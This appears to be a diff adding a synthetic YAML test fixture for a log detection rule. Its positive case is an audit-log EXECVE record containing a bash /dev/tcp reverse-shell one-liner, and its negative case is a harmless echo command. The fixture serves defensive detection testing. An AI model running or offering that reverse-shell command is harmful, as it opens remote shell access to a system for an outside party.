@@ -1,0 +1,14 @@
+df_id: L04
+provenance: synthetic (authored)
+positive:
+  - note: bash /dev/tcp reverse shell
+    log_format: audit
+    location: /var/log/audit/audit.log
+    event: 'type=EXECVE msg=audit(1733500005.123:461): argc=3 a0="bash" a1="-c" a2="bash -i >& /dev/tcp/127.0.0.1/4444 0>&1"'
+    expect_rule_id: 110160
+negative:
+  - note: benign bash -c echo
+    log_format: audit
+    location: /var/log/audit/audit.log
+    event: 'type=EXECVE msg=audit(1733500006.123:462): argc=3 a0="bash" a1="-c" a2="echo DF-run-marker"'
+    expect_rule_id: null
